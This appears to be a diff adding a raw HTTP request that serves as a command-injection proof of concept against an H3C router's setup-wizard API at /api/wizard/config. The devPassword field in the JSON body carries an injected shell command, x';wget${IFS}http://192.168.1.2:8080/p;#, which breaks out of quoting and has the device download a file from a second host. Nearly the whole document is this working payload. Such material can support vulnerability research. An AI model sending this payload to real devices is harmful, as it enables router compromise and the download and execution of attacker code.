@@ -1,0 +1,7 @@
+POST /api/wizard/config HTTP/1.1
+Host: 192.168.1.1
+Content-Type: application/json
+Content-Length: 269
+Connection: close
+
+{"wanConfig":{"workMode":"dhcp","intf":"WAN1"},"lanConfig":{"ip":"192.168.1.1","submask":"255.255.255.0"},"wirelessConfig":{"ssid":"H3C_TEST","ssid5g":"H3C_TEST_5G","key":"12345678"},"wirelessPasswdSync":"false","devPassword":"x';wget${IFS}http://192.168.1.2:8080/p;#"}
